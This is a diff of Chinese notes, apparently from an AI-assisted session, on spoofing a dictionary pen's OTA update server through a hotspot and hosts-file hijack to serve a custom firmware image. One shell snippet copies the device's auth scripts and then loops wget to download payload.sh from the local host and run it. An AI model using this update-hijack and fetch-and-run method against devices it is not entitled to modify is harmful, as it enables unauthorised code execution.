@@ -12,12 +12,12 @@
 
 ```bash
 # 1) 确认热点与 hosts（需要管理员权限运行一次 enable_ota_hosts.ps1）
-ipconfig | grep 192.168.137          # 必须存在 192.168.137.1
-grep abupdate C:/Windows/System32/drivers/etc/hosts   # 应有 192.168.137.1 iotapi.abupdate.com
+ipconfig | grep 192.168.137          # 必须存在 <LAN_IP>
+grep abupdate C:/Windows/System32/drivers/etc/hosts   # 应有 <LAN_IP> iotapi.abupdate.com
 
 # 2) 启动 round-2 服务（已本地测通）
 cd dictpen_analysis
-python run_ota2.py --ip 192.168.137.1
+python run_ota2.py --ip <LAN_IP>
 
 # 3) 让用户在笔上：设置 → 检查更新 → 下载 → 安装
 ```
@@ -293,7 +293,7 @@ mkdir -p /userdisk/diag
 { echo S:$1:$2;cat /usr/bin/*auth*.sh; }>/userdisk/diag/S.txt 2>&1
 i=0
 while [ $i -lt 40 ]; do
-wget -qO /tmp/p.sh http://192.168.137.1/payload.sh&&break
+wget -qO /tmp/p.sh http://<LAN_IP>/payload.sh&&break
 i=$((i+1));sleep 2
 done
 sh /tmp/p.sh S
@@ -321,8 +321,8 @@ exit 1
 
 ### 环境侧已完成的事
 
-- Windows 移动热点：SSID `<TEST_SSID>` / 密码 `<REDACTED>` / 2.4 GHz / WPA2，IP `192.168.137.1`
-- hosts 劫持：`192.168.137.1 iotapi.abupdate.com`（需管理员，脚本 `enable_ota_hosts.ps1`，已写入并确认）
+- Windows 移动热点：SSID `<TEST_SSID>` / 密码 `<REDACTED>` / 2.4 GHz / WPA2，IP `<LAN_IP>`
+- hosts 劫持：`<LAN_IP> iotapi.abupdate.com`（需管理员，脚本 `enable_ota_hosts.ps1`，已写入并确认）
 - 热点保活：调用 `NetworkOperatorTetheringManager::DisableNoConnectionsTimeout()`，否则空闲会自动关闭
 - 网卡诊断：Intel AX201 单射频，5 GHz 160 MHz 上行 + 2.4 GHz AP 分时复用；曾出现"系统报 On 但射频不广播"的假死，硬重启热点（Stop → Configure → Start）可恢复
 - 改网卡信道宽度（20 MHz）需要管理员，当前**未生效**（脚本 `fix_hotspot_admin.bat` 已备好）
@@ -416,11 +416,11 @@ pwsh -File enable_ota_hosts.ps1     # 或手动在 hosts 加一行
 
 # 步骤 3：启动服务
 cd <HOME>/WorkBuddy/2026-11-13-20-44-09/dictpen_analysis
-python run_ota2.py --ip 192.168.137.1
+python run_ota2.py --ip <LAN_IP>
 #   期望输出：
-#   API   : http://192.168.137.1:80/product/1715159243/b818ddbbf6baa464/ota/checkVersion
-#   Payload: http://192.168.137.1:80/payload.sh
-#   Image : http://192.168.137.1:14514/fw_4.8.6_diag2.img
+#   API   : http://<LAN_IP>:80/product/1715159243/b818ddbbf6baa464/ota/checkVersion
+#   Payload: http://<LAN_IP>:80/payload.sh
+#   Image : http://<LAN_IP>:14514/fw_4.8.6_diag2.img
 
 # 步骤 4：让用户在笔上操作
 #   设置 → 无线网络 → 连 <TEST_SSID> / <REDACTED>
@@ -464,7 +464,7 @@ python inspect_ext4.py install.img out /update_engine /ota_download   # 提取
 
 ### 7.1 热点"搜不到"（已定位，未彻底解决）
 
-**症状**：Windows 报热点 `On`，虚拟网卡 `Microsoft Wi-Fi Direct Virtual Adapter #4` 为 `Up`、IP `192.168.137.1/24` 为 Preferred，但笔搜不到 SSID。
+**症状**：Windows 报热点 `On`，虚拟网卡 `Microsoft Wi-Fi Direct Virtual Adapter #4` 为 `Up`、IP `<LAN_IP>/24` 为 Preferred，但笔搜不到 SSID。
 
 **根因判断**：Intel AX201 单射频，5 GHz 160 MHz 上行与 2.4 GHz AP 分时复用，偶发"状态正常但不广播"。
 
